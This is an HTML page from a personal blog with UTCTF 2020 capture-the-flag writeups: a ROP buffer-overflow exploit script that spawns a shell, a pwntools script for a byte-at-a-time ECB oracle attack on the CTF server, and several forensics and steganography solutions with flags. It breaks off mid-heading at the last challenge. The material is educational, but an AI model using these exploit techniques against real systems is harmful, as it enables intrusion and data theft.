@@ -1,0 +1,570 @@
+<!DOCTYPE html>
+<html lang="en-US">
+  <head>
+
+    <!-- Favicon -->
+    <link rel="icon" href="/favicon.ico" type="image/x-icon" />
+    <!-- Global site tag (gtag.js) - Google Analytics -->
+    <script async src="https://www.googletagmanager.com/gtag/js?id=UA-125438475-1"></script>
+    <script>
+      window.dataLayer = window.dataLayer || [];
+      function gtag(){dataLayer.push(arguments);}
+      gtag('js', new Date());
+
+      gtag('config', 'UA-125438475-1');
+    </script>
+
+    <meta charset='utf-8'>
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <link rel="stylesheet" href="/assets/css/style.css?v=bcbe59b97443d4208e1bb616f78a25aac6de24cf">
+
+    
+      <meta property="og:image:secure_url" content="http://localhost:4000/images/CTF/UTCTF2020/logo.png" />
+    
+
+<!-- Begin Jekyll SEO tag v2.5.0 -->
+<title>UTCTF 2020 | RazviOverflow</title>
+<meta name="generator" content="Jekyll v3.7.3" />
+<meta property="og:title" content="UTCTF 2020" />
+<meta name="author" content="Razvi" />
+<meta property="og:locale" content="en_US" />
+<meta name="description" content="UTCTF CTF 2020 challenge writeups." />
+<meta property="og:description" content="UTCTF CTF 2020 challenge writeups." />
+<link rel="canonical" href="http://localhost:4000/ctfwriteups/UTCTF2020/" />
+<meta property="og:url" content="http://localhost:4000/ctfwriteups/UTCTF2020/" />
+<meta property="og:site_name" content="RazviOverflow" />
+<meta property="og:image" content="http://localhost:4000/images/CTF/UTCTF2020/logo.png" />
+<meta property="og:type" content="article" />
+<meta property="article:published_time" content="2020-03-09T00:00:00+01:00" />
+<script type="application/ld+json">
+{"description":"UTCTF CTF 2020 challenge writeups.","author":{"@type":"Person","name":"Razvi"},"@type":"BlogPosting","url":"http://localhost:4000/ctfwriteups/UTCTF2020/","image":"http://localhost:4000/images/CTF/UTCTF2020/logo.png","headline":"UTCTF 2020","dateModified":"2020-03-09T00:00:00+01:00","datePublished":"2020-03-09T00:00:00+01:00","mainEntityOfPage":{"@type":"WebPage","@id":"http://localhost:4000/ctfwriteups/UTCTF2020/"},"@context":"http://schema.org"}</script>
+<!-- End Jekyll SEO tag -->
+
+
+  </head>
+
+  <body>
+
+    <header style="padding-top: 10px; padding-bottom: 10px; margin-bottom: 10px;">
+      <div class="container">
+        <h1>RazviOverflow</h1>
+        <h2 style="color: #666;">Exploit code, not people.</h2>
+
+        <section id="downloads">
+          
+          <a href="/" class="btn btn-root-page"><span class="icon"></span>Root page</a>
+          <a href="https://twitter.com/razvieu?lang=en" class="btn btn-twitter"><span class="icon"></span>Twitter</a>
+          <a href="http://github.com/RazviOverflow/razvioverflow.github.io" class="btn btn-github"><span class="icon"></span>View on GitHub</a>
+        </section>
+      </div>
+    </header>
+
+    <div class="container">
+
+      
+
+      <section id="title" style="margin-bottom: 0px;">
+        <h1 style="font-size: 30px; margin-bottom: 0px;">UTCTF 2020</h1>
+        
+          <date style="font-size: 13px; color: #666;">Posted on 09 Mar 2020. 
+              <!-- 
+              
+              
+                Last modified on .
+               -->
+          </date>
+        
+      </section>
+
+      
+      <section id="tags">
+          <span>
+                
+                  
+                  <a href="/tags/ctf"><nobr>ctf</nobr></a>
+                
+                  
+                  <a href="/tags/writeup"><nobr>writeup</nobr></a>
+                
+                  
+                  <a href="/tags/utctf"><nobr>utctf</nobr></a>
+                
+                  
+                  <a href="/tags/isss"><nobr>isss</nobr></a>
+                
+                  
+                  <a href="/tags/information and systems security society"><nobr>information and systems security society</nobr></a>
+                
+          </span>
+      </section>
+      
+      <section align="justify" id="main_content">
+        <p align="center">
+  <img src="/images/CTF/UTCTF2020/logo.png" />
+</p>
+
+<p>Main event page: <a href="https://www.isss.io/utctf/">https://www.isss.io/utctf/</a><br />
+Main CTF page: <a href="https://utctf.live/">https://utctf.live/</a></p>
+
+<p>UTCTF was a very good online CTF both in terms of challenges quality and community support via their discord channel. It was organized by the Information and Systems Security Society (<a href="https://twitter.com/utisss">ISSS</a>) from The University of Texas at Austin. This time, however, our team (including me) didn’t have a lot of free time to dedicate to the CTF due to personal reasons. However, the most important thing for us is that we enjoyed the experience, the challenges were really fun (it’s pretty obvious the authors put a lot of effort into it) and we learned a lot :). That’s what matters the most.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/team_score.png" />
+</p>
+
+<p>I’d like to thank <a href="https://twitter.com/ManuSanchez54">Kashmir54</a> for participating along with me. Also <a href="">Astr0</a> for dedicating the little time he had.</p>
+
+<p>The CTF had several categories but, this time, I decided to focus on forensics <em>(I’m talking in first person here because these are writeups of challenges that I solved and documented throughout the process)</em>. The writeups included in this page are:</p>
+
+<ul>
+  <li>Exploiting:
+    <ul>
+      <li>bof</li>
+    </ul>
+  </li>
+  <li>Cryptography:
+    <ul>
+      <li>Random ECB</li>
+    </ul>
+  </li>
+  <li>Reversing:
+    <ul>
+      <li>Basics</li>
+    </ul>
+  </li>
+  <li>Forensics:
+    <ul>
+      <li>Observer Closely, 1 Frame per Minute, [Basics] Forensics, Spectre, Zero, The Legend of Hackerman 1 and The Legend of Hackerman 2.</li>
+    </ul>
+  </li>
+</ul>
+
+<h1 id="exploiting">Exploiting</h1>
+<h2 id="bof">bof</h2>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/bof0.png" />
+</p>
+
+<p>After downloading the binary and analyzing it with <code class="highlighter-rouge">file</code>, <code class="highlighter-rouge">binwalk</code> and <code class="highlighter-rouge">strings</code>, nothing catches my eye except “get_flag”, which is the name of a function we’ll later see.</p>
+
+<p>I decided to debug the binary with Radare2 without GUI (Cutter).</p>
+
+<p>Disassembling the <code class="highlighter-rouge">main</code> function reveals that there is nothing special to it aside from a <code class="highlighter-rouge">gets</code> call, which is natively vulnerable to buffer overflows.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/bof1.png" />
+</p>
+
+<p>Inspecting the declared functions (<em>symbols</em>) of the binary allows us to see there is a <code class="highlighter-rouge">get_flag</code> function that calls a shell via <code class="highlighter-rouge">execve("/bin/sh")</code>.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/bof2.png" />
+</p>
+
+<p>That’s great. We could simply overwrite <code class="highlighter-rouge">gets</code> return address with the address of <code class="highlighter-rouge">execve</code>. Alas, we can’t since there is a condition that must be met in order to execute <code class="highlighter-rouge">execve</code>. At address <code class="highlighter-rouge">0x4005f5</code> the cpu will check whether the content of <code class="highlighter-rouge">edi</code> register is equal to <code class="highlighter-rouge">0xdeadbeef</code>.</p>
+
+<p>We have no control over the <code class="highlighter-rouge">edi</code> register whatsoever. We could, however, think about executing a shellcode in the stack or maybe ROP (Return Oriented Programming).</p>
+
+<p>After checking the binary’s protections, the shellcode is immediately discarded since the <code class="highlighter-rouge">nx</code> bit is enabled. However, the code is not position independent (<code class="highlighter-rouge">pic</code>) and we can try ROP.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/bof3.png" />
+</p>
+
+<p>In order to pass the check at the <code class="highlighter-rouge">get_flag</code> function, we need a gadget that writes some value we control into the <code class="highlighter-rouge">edi</code> register. Either of the following gadgets will be enough:</p>
+<div class="highlighter-rouge"><div class="highlight"><pre class="highlight"><code>pop edi;
+ret;
+</code></pre></div></div>
+<p>or</p>
+<div class="highlighter-rouge"><div class="highlight"><pre class="highlight"><code>pop rdi;
+ret;
+</code></pre></div></div>
+
+<p>I will use r2 to find the gadgets but you can use whatever tool is of your preference: ROPgadget, ropper, etc…</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/bof4.png" />
+</p>
+
+<p>Now that we have the gadget we need, we can create the exploit. We know beforehand that the buffer passed to <code class="highlighter-rouge">gets</code> is 0x70 or 112 bytes long (instruction at address 0x4005c8).</p>
+
+<p>So, our script will meet the following skeleton:</p>
+
+<div class="highlighter-rouge"><div class="highlight"><pre class="highlight"><code>| 112 padding bytes to fill buffer | 8  padding bytes to fill saved rbp | address of gadget 
+| value to put into `rdi` | address of `get_flag` |
+</code></pre></div></div>
+
+<p>This is the script I used:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># RazviOverflow</span>
+<span class="kn">from</span> <span class="nn">struct</span> <span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">payload</span> <span class="o">=</span> <span class="n">b</span><span class="s">'A'</span><span class="o">*</span><span class="mi">112</span>
+<span class="n">payload</span> <span class="o">+=</span> <span class="n">b</span><span class="s">'B'</span><span class="o">*</span><span class="mi">8</span> <span class="c"># Saved RBP</span>
+
+<span class="n">gadget_addr</span> <span class="o">=</span> <span class="mh">0x00400693</span> <span class="c"># Gadget address</span>
+<span class="n">rdi_canary</span> <span class="o">=</span> <span class="mh">0xdeadbeef</span> <span class="c"># RDI value to pass check</span>
+<span class="n">get_flag_addr</span> <span class="o">=</span> <span class="mh">0x004005ea</span> <span class="c"># get_flag address</span>
+
+<span class="n">gadget_addr</span> <span class="o">=</span> <span class="n">pack</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">gadget_addr</span><span class="p">)</span>
+<span class="n">rdi_canary</span> <span class="o">=</span> <span class="n">pack</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">rdi_canary</span><span class="p">)</span>
+<span class="n">get_flag_addr</span> <span class="o">=</span> <span class="n">pack</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">get_flag_addr</span><span class="p">)</span>
+
+<span class="k">print</span><span class="p">(</span><span class="n">payload</span> <span class="o">+</span> <span class="n">gadget_addr</span> <span class="o">+</span> <span class="n">rdi_canary</span> <span class="o">+</span> <span class="n">get_flag_addr</span><span class="p">)</span>
+</code></pre></div></div>
+
+<p>Simply execute the script, redirect the output to a file and use it as input for the binary.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/bof5.png" />
+</p>
+
+<p><strong>DO NOT FORGET</strong> about the <code class="highlighter-rouge">(cat input; cat)</code> trick since you will otherwise not be able to input commands in the spawned shell. You want to cat the contents of input and afterward cat without a parameter so whatever you write gets passed to the remote shell.</p>
+
+<p>The flag is: utflag{thanks_for_the_string_!!!!!!}</p>
+
+<h1 id="cryptography">Cryptography</h1>
+<h2 id="random-ecb">Random ECB</h2>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/ecb0.png" />
+</p>
+
+<p>The code of the provided file <code class="highlighter-rouge">server.py</code> is the following one:</p>
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">from</span> <span class="nn">Crypto.Cipher</span> <span class="kn">import</span> <span class="n">AES</span>
+<span class="kn">from</span> <span class="nn">Crypto.Util.Padding</span> <span class="kn">import</span> <span class="n">pad</span>
+<span class="kn">from</span> <span class="nn">Crypto.Random</span> <span class="kn">import</span> <span class="n">get_random_bytes</span>
+<span class="kn">from</span> <span class="nn">Crypto.Random.random</span> <span class="kn">import</span> <span class="n">getrandbits</span>
+<span class="kn">from</span> <span class="nn">secret</span> <span class="kn">import</span> <span class="n">flag</span>
+
+<span class="n">KEY</span> <span class="o">=</span> <span class="n">get_random_bytes</span><span class="p">(</span><span class="mi">16</span><span class="p">)</span>
+
+<span class="k">def</span> <span class="nf">aes_ecb_encrypt</span><span class="p">(</span><span class="n">plaintext</span><span class="p">,</span> <span class="n">key</span><span class="p">):</span>
+    <span class="n">cipher</span> <span class="o">=</span> <span class="n">AES</span><span class="o">.</span><span class="n">new</span><span class="p">(</span><span class="n">key</span><span class="p">,</span> <span class="n">AES</span><span class="o">.</span><span class="n">MODE_ECB</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">cipher</span><span class="o">.</span><span class="n">encrypt</span><span class="p">(</span><span class="n">plaintext</span><span class="p">)</span>
+
+
+<span class="k">def</span> <span class="nf">encryption_oracle</span><span class="p">(</span><span class="n">plaintext</span><span class="p">):</span>
+    <span class="n">b</span> <span class="o">=</span> <span class="n">getrandbits</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span>
+    <span class="n">plaintext</span> <span class="o">=</span> <span class="n">pad</span><span class="p">((</span><span class="n">b</span><span class="s">'A'</span> <span class="o">*</span> <span class="n">b</span><span class="p">)</span> <span class="o">+</span> <span class="n">plaintext</span> <span class="o">+</span> <span class="n">flag</span><span class="p">,</span> <span class="mi">16</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">aes_ecb_encrypt</span><span class="p">(</span><span class="n">plaintext</span><span class="p">,</span> <span class="n">KEY</span><span class="p">)</span><span class="o">.</span><span class="nb">hex</span><span class="p">()</span>
+
+
+<span class="k">if</span> <span class="n">__name__</span> <span class="o">==</span> <span class="s">'__main__'</span><span class="p">:</span>
+    <span class="k">while</span> <span class="bp">True</span><span class="p">:</span>
+        <span class="k">print</span><span class="p">(</span><span class="s">"Input a string to encrypt (input 'q' to quit):"</span><span class="p">)</span>
+        <span class="n">user_input</span> <span class="o">=</span> <span class="nb">input</span><span class="p">()</span>
+        <span class="k">if</span> <span class="n">user_input</span> <span class="o">==</span> <span class="s">'q'</span><span class="p">:</span>
+            <span class="k">break</span>
+        <span class="n">output</span> <span class="o">=</span> <span class="n">encryption_oracle</span><span class="p">(</span><span class="n">user_input</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span>
+        <span class="k">print</span><span class="p">(</span><span class="s">"Here is your encrypted string, have a nice day :)"</span><span class="p">)</span>
+        <span class="k">print</span><span class="p">(</span><span class="n">output</span><span class="p">)</span>
+</code></pre></div></div>
+
+<p>It looks quite simple but, nevertheless, there are some things that must be understood in order to solve it:</p>
+
+<ul>
+  <li>The code is using the <a href="https://pycryptodome.readthedocs.io/en/latest/src/util/util.htmls">padding function</a> without specifying a padding scheme. That is, it will use the default <em>pkcs7</em>.</li>
+  <li>The block size is 16 bytes long.</li>
+  <li>The encryption mode is ECB.</li>
+  <li>The text sent to the server is appended <strong>before/in front of</strong> the flag.</li>
+  <li>The plaintext will be randomly concatenated to the char ‘A’. That is, sometimes the program will encrypt be ‘A’+plaintext+flag and other simply plaintext+flag. This happens randomly.</li>
+</ul>
+
+<p><em>Please bear in mind that all these writeups and conclusions are the result of several tryouts and tests with the challenges and understanding what happens inside the computer, the underlying concept.</em></p>
+
+<p>The attack this encryption algorithm is vulnerable to is called <em>chosen  plaintext attack.</em> There are plenty of resources across the Internet <a href="https://crypto.stackexchange.com/questions/42891/chosen-plaintext-attack-on-aes-in-ecb-mode">explaining</a> the <a href="https://security.stackexchange.com/questions/62078/how-are-chosen-plaintext-attacks-against-ecb-implemented-in-the-real-world">attack</a>.</p>
+
+<p>Now, in order to carry out the known ciphertext attack, we must simply leak byte per byte until we get the full flag. Since ECB encrypts each block independently, we don’t have to worry about anything else.</p>
+
+<p>The solution I implemented works as follows. Since I Know the plaintext will be concatenated with the flag and, sometimes, there will be a random A at the beginning, given the block size 16 I can simply request, let’s say, “A”*15 several times until I have both possible values. These values are the encryption of “A”*15 and “A”<em>(randomly appended)</em>+”A”*15. One of them, I don’t know which one, will contain the encrypted message corresponding to “A”*15 and the first letter of the flag. The logic behind this is that I can abuse the concatenation of the plaintext (which I control) and the flag in order to encrypt in one block 15 chars that I control and one letter from the flag. Then I can request the server to encrypt those 15 chars and very printable character from the ASCII table. When the two encrypted messages are the same, it means that I know the first letter of the flag. When i got the first letter of the flag, I repeat the process only this time I’ll be encrypting 14 padding letters + the first char of the flag + the new letter to leak.</p>
+
+<p>The script used to leak the flag is explained below. The script is rudimentary and it could be improved in several ways:</p>
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c">#!/usr/bin/python2</span>
+<span class="c"># RazviOverflow</span>
+
+<span class="c"># The script is meant to leak the byte one by one. Add it by hand to the flag and re-execute the script. </span>
+<span class="kn">from</span> <span class="nn">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+<span class="kn">import</span> <span class="nn">string</span>
+
+<span class="n">url</span> <span class="o">=</span> <span class="s">"ecb.utctf.live"</span>
+<span class="n">port</span> <span class="o">=</span> <span class="mi">9003</span>
+
+<span class="n">flag</span> <span class="o">=</span> <span class="s">"utflag{"</span> <span class="c">## Obtained flag is: utflag{3cb_w17h_r4nd0m_pr3f1x}</span>
+<span class="n">plaintext</span> <span class="o">=</span> <span class="s">"A"</span><span class="o">*</span><span class="p">(</span><span class="mi">32</span> <span class="o">-</span> <span class="p">(</span><span class="nb">len</span><span class="p">(</span><span class="n">flag</span><span class="p">)</span><span class="o">+</span><span class="mi">1</span><span class="p">))</span> <span class="c"># Give the padding oracle some room an additional byte to guess</span>
+
+<span class="n">r</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="n">url</span><span class="p">,</span> <span class="n">port</span><span class="p">)</span>
+<span class="n">found</span> <span class="o">=</span> <span class="mi">0</span>
+
+<span class="k">def</span> <span class="nf">get_encryption</span><span class="p">(</span><span class="n">text_to_encrypt</span><span class="p">):</span>
+  <span class="n">r</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">text_to_encrypt</span><span class="o">+</span><span class="s">"</span><span class="se">\n</span><span class="s">"</span><span class="p">)</span>
+  <span class="k">return</span> <span class="n">r</span><span class="o">.</span><span class="n">recv</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s">"utf-8"</span><span class="p">)</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s">"</span><span class="se">\n</span><span class="s">"</span><span class="p">)[</span><span class="mi">1</span><span class="p">]</span>
+
+<span class="k">def</span> <span class="nf">get_auxiliar_encryption</span><span class="p">(</span><span class="n">string_to_request</span><span class="p">,</span> <span class="n">string_to_avoid</span><span class="p">):</span>
+  <span class="n">r</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">string_to_request</span><span class="o">+</span><span class="s">"</span><span class="se">\n</span><span class="s">"</span><span class="p">)</span>
+  <span class="n">discover_byte_b</span> <span class="o">=</span> <span class="n">r</span><span class="o">.</span><span class="n">recv</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s">"utf-8"</span><span class="p">)</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s">"</span><span class="se">\n</span><span class="s">"</span><span class="p">)[</span><span class="mi">1</span><span class="p">]</span>
+  <span class="k">while</span> <span class="n">discover_byte_b</span> <span class="o">==</span> <span class="n">string_to_avoid</span><span class="p">:</span>
+    <span class="n">r</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">string_to_request</span><span class="o">+</span><span class="s">"</span><span class="se">\n</span><span class="s">"</span><span class="p">)</span>
+    <span class="n">discover_byte_b</span> <span class="o">=</span> <span class="n">r</span><span class="o">.</span><span class="n">recv</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s">"utf-8"</span><span class="p">)</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s">"</span><span class="se">\n</span><span class="s">"</span><span class="p">)[</span><span class="mi">1</span><span class="p">]</span>
+  <span class="k">return</span> <span class="n">discover_byte_b</span>
+
+<span class="k">print</span><span class="p">(</span><span class="n">r</span><span class="o">.</span><span class="n">recv</span><span class="p">())</span>
+
+<span class="c">## Getting both possible values for the encoded string</span>
+<span class="n">discover_byte_a</span> <span class="o">=</span> <span class="n">get_encryption</span><span class="p">(</span><span class="n">plaintext</span><span class="p">)</span>
+<span class="n">discover_byte_b</span> <span class="o">=</span> <span class="n">get_auxiliar_encryption</span><span class="p">(</span><span class="n">plaintext</span><span class="p">,</span> <span class="n">discover_byte_a</span><span class="p">)</span>
+
+<span class="n">discover_byte_a</span> <span class="o">=</span> <span class="n">discover_byte_a</span><span class="p">[</span><span class="mi">32</span><span class="p">:</span><span class="mi">64</span><span class="p">]</span>
+<span class="n">discover_byte_b</span> <span class="o">=</span> <span class="n">discover_byte_b</span><span class="p">[</span><span class="mi">32</span><span class="p">:</span><span class="mi">64</span><span class="p">]</span>
+
+<span class="c">#print "DISOCVER BYTE IS " + discover_byte</span>
+<span class="c">#sys.exit()</span>
+
+<span class="k">print</span> <span class="s">"Discover_byte_a is:</span><span class="se">\n</span><span class="s">"</span> <span class="o">+</span> <span class="n">discover_byte_a</span>
+<span class="k">print</span> <span class="s">"Discover_byte_b is:</span><span class="se">\n</span><span class="s">"</span> <span class="o">+</span> <span class="n">discover_byte_b</span>
+
+<span class="k">while</span> <span class="ow">not</span> <span class="n">found</span><span class="p">:</span>
+  <span class="k">for</span> <span class="n">char</span> <span class="ow">in</span> <span class="n">string</span><span class="o">.</span><span class="n">printable</span><span class="p">:</span>
+    <span class="k">print</span> <span class="s">"Trying char: "</span> <span class="o">+</span> <span class="n">plaintext</span><span class="o">+</span><span class="n">flag</span><span class="o">+</span><span class="n">char</span>
+    <span class="n">new_encrypted_text_a</span> <span class="o">=</span> <span class="n">get_encryption</span><span class="p">(</span><span class="n">plaintext</span><span class="o">+</span><span class="n">flag</span><span class="o">+</span><span class="n">char</span><span class="p">)</span>
+    <span class="n">new_encrypted_text_b</span> <span class="o">=</span> <span class="n">get_auxiliar_encryption</span><span class="p">(</span><span class="n">plaintext</span><span class="o">+</span><span class="n">flag</span><span class="o">+</span><span class="n">char</span> <span class="p">,</span><span class="n">new_encrypted_text_a</span><span class="p">)</span>
+
+    <span class="c">## The size im trimming the string to is the double of the padding + flag + byte to discover</span>
+    <span class="c">## That is, the blocksize (16) in hexadecimal (32)</span>
+    <span class="n">new_encrypted_text_a</span> <span class="o">=</span> <span class="n">new_encrypted_text_a</span><span class="p">[</span><span class="mi">32</span><span class="p">:</span><span class="mi">64</span><span class="p">]</span> 
+    <span class="n">new_encrypted_text_b</span> <span class="o">=</span> <span class="n">new_encrypted_text_b</span><span class="p">[</span><span class="mi">32</span><span class="p">:</span><span class="mi">64</span><span class="p">]</span>
+
+    <span class="k">print</span> <span class="n">new_encrypted_text_a</span>
+    <span class="k">print</span> <span class="n">new_encrypted_text_b</span>
+    <span class="k">if</span> <span class="p">(</span><span class="n">new_encrypted_text_a</span> <span class="o">==</span> <span class="n">discover_byte_a</span> <span class="ow">and</span> <span class="n">new_encrypted_text_b</span> <span class="o">==</span> <span class="n">discover_byte_b</span><span class="p">)</span> <span class="ow">or</span> <span class="p">(</span><span class="n">new_encrypted_text_a</span> <span class="o">==</span> <span class="n">discover_byte_b</span> <span class="ow">and</span> <span class="n">new_encrypted_text_b</span> <span class="o">==</span> <span class="n">discover_byte_a</span><span class="p">):</span>
+      <span class="k">print</span> <span class="s">"Possible new flag char: "</span> <span class="o">+</span> <span class="n">char</span><span class="o">.</span><span class="n">encode</span><span class="p">(</span><span class="s">"utf-8"</span><span class="p">)</span>
+      <span class="n">found</span> <span class="o">=</span> <span class="mi">1</span>
+      <span class="k">break</span>
+
+</code></pre></div></div>
+
+<p>I know the flag will start with <em>utflag{</em> so I can include it already in the global flag variable.</p>
+
+<p>The plaintext I’ll be using is the padding used in front of the flag and the letter to leak.</p>
+
+<p>When I’m requesting the server to encrypt some text, I’m splitting the response by the ‘\n’ char and using the second element of the array because the server’s response is something like:
+<code class="highlighter-rouge">
+Here is your encrypted message:
+1337deadbeefcafedood1337
+</code>
+So I’m basically isolating the hex encoded response.</p>
+
+<p>With <code class="highlighter-rouge">get_auxiliar_encryption</code> function, I’m doing the same exact thing except that I want a different result. This way I can get the encrypted text of both my original plaintext and the one with a padded ‘A’.</p>
+
+<p>After I have both possible encrypted messages (I don’t know which one is the message with the appended ‘A’ and which one is the original, but I don’t need that information), I retrieve only the block that contains the byte/letter I will leak with the attack. That is:</p>
+
+<div class="highlighter-rouge"><div class="highlight"><pre class="highlight"><code>Each block is 32 bytes long since they are hex encoded.  
+discover_byte_a = discover_byte_a[32:64]  
+|  block1   |   block2    | rest of the encrypted message.  
+[0] ... [31]|[32] ... [63]|[64] ...
+Last position of block 2 is the byte to leak. 
+</code></pre></div></div>
+
+<p>Once the encrypted messages have been obtained, I will now request the server to encrypt again some plaintext but this time I won’t leave an empty space to be fulfilled. I will try every printable character in that position and compare the resultant encrypted message. When the encryption is equal to my previously encrypted messages (the plaintext where I used blocksize-1 padding byte so the server appends a byte from the flag, the one to be leaked) I know for sure that’s the byte of the original plaintext (the flag) since ECB mode is straightforward</p>
+
+<p>Given the 50% chance of the server appending and ‘A’ to the message, I’m repeating the same process as before. I get one encrypted message and then I request the alternative encrypted (one of them will be the encrypted with the appended A). Then, since I don’t really know which one is my original plaintext or the text with the appended ‘A’, I compare all of them. That is what the last if in the script is doing.</p>
+
+<p>Executing the script several times and each time appending the new leaked letter to the flag results in leaking all the flag.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/ecb1.png" />
+</p>
+
+<p>The flag is: utflag{3cb_w17h_r4nd0m_pr3f1x}</p>
+
+<h1 id="reversing">Reversing</h1>
+<h2 id="basics">Basics</h2>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/rev0.png" />
+</p>
+
+<p>This challenge was indeed very basic. It was enough to read zero-terminated strings contained in the binary. You can use <code class="highlighter-rouge">strings</code> to do so.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/rev1.png" />
+</p>
+
+<p>The flag is: utflag{str1ngs_1s_y0ur_fr13nd}</p>
+
+<h1 id="forensics">Forensics</h1>
+<h2 id="observe-closely">Observe closely</h2>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/observe0.png" />
+</p>
+
+<p>The image had a binary embedded into it. It can be extracted using <code class="highlighter-rouge">binwalk</code>.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/observe1.png" />
+</p>
+
+<p>The flag is utflag{2fbe9adc2ad89c71da48cabe90a121c0}</p>
+
+<h2 id="1-frame-per-minute">1 Frame per Minute</h2>
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/1frame0.png" />
+</p>
+
+<p>As the challenge description states, the file contains a SSTV transmission. In order to decode it I used <code class="highlighter-rouge">QSSTV</code>.</p>
+
+<p>You must configure QSSTV to read the file as input.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/1frame1.png" />
+</p>
+
+<p>When you click “play the receiver”, the program will ask you about the input file.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/1frame2.png" />
+</p>
+
+<p>After playing it, the flag will be revealed.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/1frame3.png" />
+</p>
+<p>The flag is: utflag{6bdfeac1e2baa12d6ac5384cdfd166b0}</p>
+
+<h2 id="basics-forensics">Basics forensics</h2>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/basics0.png" />
+</p>
+
+<p>The downloaded file is called <em>secret.jpeg</em> but it isn’t an image file.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/basics1.png" />
+</p>
+
+<p>The flag is: utflag{fil3_ext3nsi0ns_4r3nt_r34l}</p>
+
+<h2 id="spectre">Spectre</h2>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/spectre0.png" />
+</p>
+
+<p>This challenge was as easy as inspecting the spectrogram.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/spectre1.png" />
+</p>
+
+<p>The flag is: utflag{sp3tr0gr4m0ph0n3}</p>
+
+<h2 id="zero">Zero</h2>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/zero0.png" />
+</p>
+
+<p>In this challenge the downloaded file appears to be a txt file. It does indeed contain <em>Lorem ipsum…</em> but it’s size is too big for such little text.</p>
+
+<p>Using <code class="highlighter-rouge">xxd</code> or any other hex binary printer, you can see there are invisible chars/bytes in the file. These are called <a href="https://en.wikipedia.org/wiki/Wide_character">wide characters</a>.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/zero1.png" />
+</p>
+
+<p>Opening the file with vim allows you to see all of them.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/zero2.png" />
+</p>
+
+<p>You can therefore identify chars as the <a href="https://en.wikipedia.org/wiki/Zero-width_space">Zero-width space</a> what, after some research, should lead you to (Unicode Steganography with Zero-Width Characters)[https://330k.github.io/misc_tools/unicode_steganography.html].</p>
+
+<p>In order to decrypt it you must paste the contents of the file in the “Binary in Text Steganography Sample”. Paste it in the right box.</p>
+
+<p>There was a sketchy situation: you must select the text with the mouse (the whole zero.txt) and not with CTRL+A. CTRL+A selects also the side chars after the last printable character and it won’t decrypt. Using the mouse you select 957 chars, with CTRL+A you select 966.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/zero3.png" />
+</p>
+
+<p>After decoding the file using the options specified you can see in the image, simply download the hidden data as file and open it with your editor of choice. You’ll see the flag</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/zero4.png" />
+</p>
+
+<p>The flag is: utflag{whyNOT@sc11_4927aajbqk14}</p>
+
+<h2 id="the-legend-of-hackerman-1">The Legend of Hackerman 1</h2>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/hackerman1_0.png" />
+</p>
+
+<p>The downloaded file pretends to be a png file but it’s actually corrupted. Using <code class="highlighter-rouge">hexdump</code> or <code class="highlighter-rouge">xxd</code> you can inspect the bytes of the file. Doing so I realized that the file is indeed a png only that it’s missing the file signature.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/hackerman1_1.png" />
+</p>
+
+<p>After manually changing the bytes with a hex editor (I used <code class="highlighter-rouge">bless</code>), the image can be visualized.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/hackerman1_2.png" />
+</p>
+
+<p>The flag is: utflag{3lit3_h4ck3r}</p>
+
+<h2 id="the-legend-of-hackerman-2">The Legend of Hackerman 2</h2>
+
+<p align="center">
